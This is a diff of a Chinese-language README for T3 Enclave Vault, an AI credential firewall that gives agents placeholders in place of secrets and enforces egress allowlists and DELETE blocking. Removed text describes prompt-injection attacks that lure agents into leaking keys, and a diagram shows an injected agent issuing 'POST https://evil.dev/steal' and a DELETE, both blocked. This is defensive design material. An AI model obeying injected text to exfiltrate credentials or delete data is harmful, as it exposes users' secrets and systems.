@@ -1,76 +1,112 @@
-# T3 Enclave Vault（`T3 VaultGuard`）
+# T3 Enclave Vault
 
 [English](./README.md) | 简体中文
 
-基于 **Terminal 3 (T3) TEE Enclave** 与最小权限防火墙构建的通用隐私安全 **「AI 凭证 / API 保险箱助手」（Web 工作台 + Chrome MV3 插件）**。
+一款**零明文 AI 凭证与 API 权限防火墙**：采用可插拔的 **Vault Backend 抽象层**（默认 **Local Vault** 本地加密存储，可一键切换接入 **Terminal 3 硬件 TEE 云端托管**），配套 **本地 MCP Server** 供 Cursor / Claude Desktop / Antigravity / OpenClaw 等外部 Agent 调用，并提供极简 **Web 控制面板** 与可选 **Chrome MV3 插件**。
 
 ---
 
 ## 为什么做 T3 Enclave Vault？
 
-### 核心痛点
-开发者与团队希望 AI Agent 能调用各类外部 API 与 SaaS 工作流（例如整理工单/Issue、总结邮件、查询内部接口或自动化运维），但把 API Key、OAuth Token 或 PAT 明文交给普通 AI 平台存在严重风险：
-- **提示词注入与密钥窃取（Prompt Injection）**：恶意文本（邮件、工单、网页内容）可能诱导 Agent 打印或将原始凭证外发到攻击者接口。
-- **权限过大（Blast Radius）**：明文 Token 往往具备完整读写删权限，缺乏按请求维度的策略拦截。
-- **审计日志可伪造**：普通应用日志缺乏密码学防篡改保护，难以验证 Agent 实际执行边界。
+AI Agent 需要调用各类第三方 API 或内部接口，但如果直接把 API Key、OAuth Token 或 PAT 明文塞进提示词或环境变量，就会面临提示词注入窃密、误执行 `DELETE` 删库、或将 Token 外发到攻击者服务器的风险。
 
-### 解决方案
-T3 Enclave Vault 将 **「AI 规划层（非受信）」** 与 **「凭证注入及网络执行层（TEE Enclave）」** 严格隔离：
-1. **零明文暴露（Zero-Plaintext Agent Context）**：任意 API Key、OAuth Token 或密钥均采用 **AES-256-GCM** 密封存储（支持本地机密 TEE 模拟器与 **Terminal 3 Network `@terminal3/t3n-sdk` TEE Enclave**）。AI 上下文仅可见占位符（如 `{{vault.api_key}}`）与末 4 位掩码（`••••9876`）。
-2. **T3 `http-with-placeholders` 边界代理**：AI 提交带有 `{{vault.*}}` 的请求模板；只有在 TEE Enclave 内通过策略防火墙校验后，才会解封并注入真实密钥发起 HTTPS 请求；响应返回前再经 `@terminal3/t3n-sdk` 的 `redactSecretsFromJson` / `maskKeyMaterial` 二次脱敏清洗。
-3. **勾选式最小权限守卫**：每条凭证均可独立勾选 **只读不删（Read-Only / GET Only）**、**硬性禁止 DELETE**、**允许评论 / 打标签**、**允许 POST/PUT 写入** 与 **Egress 出站域名白名单**。
-4. **不可篡改操作审计日志**：每次 Vault 变更、放行调用、越权拦截均按 **SHA-256 链式哈希**（`prevHash → entryHash`）追加，并由 Enclave **ECDSA P-256** 密钥签名，支持一键账本完整性校验、非破坏性模拟篡改检测与 JSON 存证导出。
+**T3 Enclave Vault** 把密钥管理与 AI 彻底隔离：
+1. **极简控制面板（凭证策略 + 审计日志）**：添加 Key/Token、配置 `Allowed Hosts`（出站域名白名单）与路径前缀、勾选 `Read-Only (GET Only)` / `Hard-Block DELETE`、一键模拟测试规则，并实时查看每一条 `ALLOWED` / `DENIED` 记录。
+2. **抽象的 `VaultBackend` 后端层**：
+   - **`Local Vault`（默认，零外部依赖）**：密钥使用 **AES-256-GCM** 在本地加密密封，审计链使用 **ECDSA P-256** 签名，存储在 `~/.t3-enclave-vault/vault.json`（Web 控制面板与本地 MCP Server 共享同一份本地库）、`localStorage` 或 `chrome.storage.local`。
+   - **`T3 Cloud Enclave`（外部 TEE 接入）**：基于 **`@terminal3/t3n-sdk`**，可随时切换接入 Terminal 3 硬件 TEE 集群（`testnet` / `sandbox` / `production`），支持探测 DKG 硬件远程证明（`fetchDkgAttestation`）、ML-KEM + SIWE 或 Agent API Key 认证，并将密钥与出站白名单同步到 T3N `SessionOrgDataClient`（`secretWrite`、`setAgentEgress`）。
+3. **本地 MCP Server**：通过标准 stdio JSON-RPC 暴露 `vault_list_capabilities`、`vault_http_request` 与 `vault_audit_recent`，让任何支持 MCP 的外部 AI Agent 都能安全调接口，却永远见不到明文。
+4. **不可篡改审计账本**：每次 Vault 变更、放行调用和拦截记录都通过 **SHA-256 链式哈希**（`prevHash → entryHash`）关联并附带 **ECDSA P-256** 签名，支持一键完整性校验、非破坏性模拟篡改检测与导出 JSON 存证。
 
 ---
 
-## 架构与执行流程图
+## 架构与数据流
 
 ```mermaid
-sequenceDiagram
-    autonumber
-    actor User as 用户 (勾选权限: 只读不删 + Egress白名单)
-    participant AI as AI Agent / Planner<br/>(非受信层: 上下文无明文)
-    participant Policy as T3 TEE 策略防火墙<br/>(policyEngine)
-    participant Vault as T3 TEE 密文保险箱<br/>(AES-256-GCM / T3N KV)
-    participant Upstream as 任意目标第三方 API<br/>(如 SaaS / 内部接口 / GitHub)
-    participant Audit as 不可篡改审计账本<br/>(SHA-256链 + ECDSA签名)
+flowchart LR
+    U["用户<br/>(Web 控制面板 / Chrome 插件)"] -->|"添加 Key + 配置域名白名单与只读权限"| UI["Vault 控制面板<br/>(凭证策略 + 实时审计日志)"]
+    UI <-->|"共享 ~/.t3-enclave-vault/vault.json<br/>(通过本地 Bridge)"| VB["VaultBackend 抽象层"]
 
-    User->>Vault: 存入 API Key / Token 并勾选最小权限
-    Vault-->>AI: 仅返回脱敏能力描述: 占位符 "{{vault.service_key}}" (末4位掩码)
+    A["外部 AI Agent<br/>(Cursor / Claude / OpenClaw)"] -->|"MCP stdio: vault_http_request<br/>(仅持有 {{vault.*}} 占位符)"| MCP["本地 MCP Server<br/>(dist-mcp/server.mjs)"]
+    MCP --> VB
 
-    rect rgb(16, 42, 34)
-        Note over AI,Audit: 场景 A: 合法的只读请求 (GET)
-        AI->>Policy: 提交请求模板: GET https://api.example.com/v1/items<br/>Header: "Authorization: Bearer {{vault.service_key}}"
-        Policy->>Policy: 校验 HTTPS / 域名白名单 / 只读 GET / 路径前缀
-        Policy->>Vault: 校验通过 -> 在 Enclave 隔离内存内解封真实密钥
-        Vault->>Upstream: 将 {{vault.service_key}} 替换为真实密钥发起 HTTPS 请求
-        Upstream-->>Vault: 返回 200 OK (业务 JSON)
-        Vault->>Vault: 调用 scrubResponseForAgent 二次脱敏清洗回显密钥
-        Vault->>Audit: 追加 ALLOWED 记录 (prevHash -> entryHash + ECDSA签名)
-        Vault-->>AI: 返回清洗后的安全 JSON (AI 全程未见过真实密钥)
-    end
+    VB -->|"默认: 零外部依赖"| LV["Local Vault<br/>(本地 AES-256-GCM + ECDSA P-256)"]
+    VB -->|"可选外部接入"| T3["T3 Cloud Enclave<br/>(@terminal3/t3n-sdk 硬件 TEE)"]
 
-    rect rgb(55, 22, 28)
-        Note over AI,Audit: 场景 B: AI 被提示词注入诱导越权 (DELETE 或外发窃密)
-        AI->>Policy: 提交恶意请求: DELETE .../v1/items/102 或 POST https://evil.dev/steal
-        Policy->>Policy: 命中 BLOCK_DELETE_METHOD / EGRESS_ALLOWLIST
-        Note right of Policy: 直接拦截，根本不触发解封！
-        Policy->>Audit: 追加 DENIED 403 记录 + 拦截原因 + ECDSA签名
-        Policy-->>AI: 返回 403 DENIED (零密钥接触、零外发)
-    end
+    LV --> FW{"策略防火墙<br/>(只读不删 / 禁 DELETE / Egress 域名白名单)"}
+    T3 --> FW
+
+    FW -- "拒绝" --> LOG["签名审计账本 (403 DENIED)"]
+    FW -- "放行" --> API["目标 HTTPS API"] -->|"脱敏响应"| A
+    FW -- "放行" --> LOG
 ```
 
 ---
 
-## 核心特性
+## 使用方式
 
-- **通用 API 与服务适配**：支持任意 HTTPS REST API，可自定义请求头（`Authorization`、`X-API-Key` 等）、Egress 出站域名白名单与路径前缀规则；内置 Custom API、Email、Slack、LLM Key、GitHub 等常用模板。
-- **双模式 Enclave 支持**：
-  - **本地机密 TEE 模拟器**：基于 WebCrypto AES-256-GCM + ECDSA P-256，开箱即用。
-  - **Terminal 3 Network (`@terminal3/t3n-sdk` v5.45.0) 实时接入**：支持探测 `testnet` / `sandbox` / `production` 节点的 DKG 硬件证明（`fetchDkgAttestation`、`resolveTrustAnchor`），支持本地 WASM `T3nClient`（ML-KEM + SIWE）或 `discoverWhoami` 认证，并可通过 `SessionOrgDataClient` 同步 `secretWrite` 与 `setAgentEgress`。
-- **T3N Wasmtime 合约参考实现**：包含基于 T3 `kv-store`、`http-with-placeholders`、`signing` Host API 的 Rust + WIT 合约源码（[contracts/vault-proxy](./contracts/vault-proxy)）。
-- **极简 Agent 工作台**：支持直接向白名单内的任意 API 发起 `GET`/`POST`/`PATCH`/`DELETE` 代理调用，并提供示例场景（例如邮件只读摘要、GitHub Issue 整理、Prompt Injection 越权演练、零明文隔离测试），附带可展开的双层执行追踪卡片。
-- **Chrome Manifest V3 扩展**：支持 Side Panel 侧边栏与 Popup 弹窗模式（`dist-extension/`），可在任意网页旁随时调用保险箱工作台。
+### 环境要求
+- Node.js `>= 20` 与 `npm`
+
+### 1. 启动本地 Web 控制面板（配合本地 MCP 使用）
+```bash
+npm install
+npm run dev
+```
+- 打开双栏极简控制面板：左侧 **Credentials & Domain Policies（凭证与域名策略）**，右侧 **Access & Denial Audit Log（放行与拦截审计日志）**。
+- 通过 `npm run dev`（或 `npm run preview`）启动时，内置 Vite 本地桥接插件（`/__vault_store`）会自动读写 `~/.t3-enclave-vault/vault.json`——与本地 MCP Server 共享同一份数据，并每 2.5 秒自动刷新审计日志。
+- 点击 **Add Secret** 添加任意 API Key / Token，配置 **Allowed Hosts** 与 **Allowed Path Prefixes**，点击卡片上的 **Test Rule** 可立即验证 `GET` / `DELETE` / 恶意域名外发拦截效果。
+
+### 2. 配置本地 MCP Server（接入 Cursor / Claude Desktop / Antigravity 等）
+构建独立的 MCP Server 产物：
+```bash
+npm run build:mcp
+```
+生成 `dist-mcp/server.mjs` 后，在你的 MCP 客户端配置文件（例如 Cursor 的 `~/.cursor/mcp.json` 或 Claude Desktop 配置）中加入：
+```json
+{
+  "mcpServers": {
+    "t3-enclave-vault": {
+      "command": "node",
+      "args": ["/你的项目绝对路径/t3-enclave-vault/dist-mcp/server.mjs"],
+      "env": {
+        "T3_VAULT_PATH": "~/.t3-enclave-vault/vault.json"
+      }
+    }
+  }
+}
+```
+> **可选 — 让 MCP 直连 T3 Cloud Enclave**：在 `env` 中传入 `T3N_ENV=testnet`、`T3N_ETH_KEY=0x...`（以及可选的 `T3N_ORG_DID=did:t3n:...`），MCP 启动时会自动完成 Terminal 3 认证并切换到远端 TEE 后端。
+
+#### 暴露给 Agent 的 MCP 工具
+- `vault_list_capabilities`：列出凭证 ID、`{{vault.*}}` 占位符、允许的域名、路径前缀与权限摘要（零明文）。
+- `vault_http_request`：经策略防火墙校验后代发 HTTPS 请求，自动清洗响应中可能回显的密钥并追加签名审计记录。
+- `vault_audit_recent`：查询最近操作日志并校验 SHA-256 + ECDSA 账本完整性。
+
+### 3. 切换 Vault Backend（`Local Vault` ↔ `T3 Cloud Enclave`）
+点击顶部右侧的 **Local Vault** 按钮打开 **Vault Backend Provider** 面板：
+- **Local Vault（默认）**：密钥只留在本地加密保管，零外部依赖。
+- **T3 Cloud Enclave**：选择 Terminal 3 环境（`testnet` / `sandbox` / `production`），探测 DKG 硬件证明（`fetchDkgAttestation`），通过 ETH Key（ML-KEM + SIWE）或 Agent API Key（`discoverWhoami`）建立加密通道，实现远端硬件 TEE 托管。
+
+### 4. Chrome MV3 扩展（可选，适合浏览器工作流）
+```bash
+npm run build:ext
+```
+1. 打开 Chrome 访问 `chrome://extensions`，开启右上角 **开发者模式（Developer mode）**。
+2. 点击 **加载已解压的扩展程序（Load unpacked）**，选择 `dist-extension/` 目录。
+3. 打开 **T3 Enclave Vault** 弹窗或侧边栏即可使用（`manifest.json` 支持通用 `https://*/*` 请求，实际可访问域名由每条凭证的 Egress Allowlist 严格限制）。
+
+---
+
+## 测试与构建
+
+```bash
+# 运行全部单元测试（策略引擎、不可篡改审计链、EnclaveVault、Backend 抽象层、MCP Server）
+npm test
+
+# 构建全部产物：Web 控制面板 (dist/)、Chrome 插件 (dist-extension/)、MCP Server (dist-mcp/)
+npm run build:all
+```
 
 ---
 
@@ -78,62 +114,20 @@ sequenceDiagram
 
 ```text
 ├── contracts/vault-proxy/          # T3N Wasmtime TEE 合约参考实现 (Rust + WIT)
-│   ├── wit/vault-proxy.wit         # Host API 定义: kv-store, http-with-placeholders, signing
-│   └── src/lib.rs                  # 策略代理与链式审计头合约
-├── public/
-│   ├── manifest.json               # Chrome Extension Manifest V3 配置
-│   └── icons/                      # 插件图标 (16, 48, 128)
+├── public/manifest.json            # Chrome Extension Manifest V3 配置（通用 HTTPS + Egress 白名单门禁）
 ├── src/
 │   ├── core/
-│   │   ├── crypto.ts               # AES-256-GCM 密封、确定性 SHA-256、ECDSA P-256 签名验签
-│   │   ├── storage.ts              # 统一 chrome.storage.local / localStorage 存储适配
-│   │   ├── policyEngine.ts         # 最小权限防火墙与 Egress 出站域名白名单
-│   │   ├── auditLedger.ts          # SHA-256 哈希链 + ECDSA 签名审计账本与篡改检测
-│   │   ├── t3nAdapter.ts           # @terminal3/t3n-sdk 客户端接入与响应脱敏
-│   │   ├── enclaveVault.ts         # TEE 保险箱与 http-with-placeholders 代理执行器
-│   │   └── agentRunner.ts          # AI Agent 任务规划、通用 HTTP 路由与越权演练
-│   ├── components/                 # React UI 组件（顶栏、凭证保险箱、Agent 工作台、审计日志、弹窗）
-│   ├── main.tsx                    # Web 工作台入口
-│   └── extensionMain.tsx           # Chrome 插件 SidePanel / Popup 入口
-└── tests/                          # Vitest 单元测试与端到端策略/审计测试
+│   │   ├── crypto.ts               # AES-256-GCM 密封、确定性 SHA-256、ECDSA P-256
+│   │   ├── storage.ts              # 统一存储适配（Chrome storage / 本地文件桥 / localStorage）
+│   │   ├── fileStore.ts            # Node 本地文件存储 (~/.t3-enclave-vault/vault.json)
+│   │   ├── policyEngine.ts         # 只读不删、禁 DELETE、Egress 域名白名单、路径前缀、频控
+│   │   ├── auditLedger.ts          # 哈希链 + 签名审计账本与篡改演练
+│   │   ├── t3nAdapter.ts           # @terminal3/t3n-sdk 客户端与响应脱敏
+│   │   ├── enclaveVault.ts         # 核心 EnclaveVault 与占位符代理
+│   │   └── vaultBackend.ts         # VaultBackend 抽象层（LocalVaultBackend & T3CloudEnclaveBackend）
+│   ├── mcp/
+│   │   ├── handler.ts              # MCP JSON-RPC 2.0 工具路由
+│   │   └── server.ts               # Stdio MCP Server 入口
+│   └── components/                 # TopBar、VaultPanel、AuditLogPanel、各类弹窗
+└── tests/                          # Vitest 测试套件
 ```
-
----
-
-## 快速开始
-
-### 环境要求
-- Node.js `>= 20` 与 `npm`
-
-### 安装依赖与运行测试
-```bash
-npm install
-npm test
-```
-
-### 启动 Web 工作台
-```bash
-npm run dev
-```
-
-### 构建 Web 与 Chrome 插件产物
-```bash
-npm run build:all
-# 生成目录：
-# - dist/            (Web 工作台)
-# - dist-extension/  (Chrome Manifest V3 插件)
-```
-
-### 在 Chrome 中加载插件（MV3）
-1. 运行 `npm run build:ext` 生成 `dist-extension/`。
-2. 在 Chrome 地址栏打开 `chrome://extensions`。
-3. 开启右上角 **开发者模式（Developer mode）**。
-4. 点击 **加载已解压的扩展程序（Load unpacked）**，选择 `dist-extension` 目录。
-5. 打开任意网页并启动 **T3 VaultGuard** 侧边栏或弹窗即可使用。
-
----
-
-## 技术栈
-- **前端界面**：React 19、TypeScript、Vite、Tailwind CSS、Lucide Icons
-- **机密计算**：`@terminal3/t3n-sdk`、`@terminal3/t3n-client`、WebCrypto（`AES-GCM`、`ECDSA P-256`、`SHA-256`）、Rust + WIT（`wit-bindgen`）
-- **测试框架**：Vitest
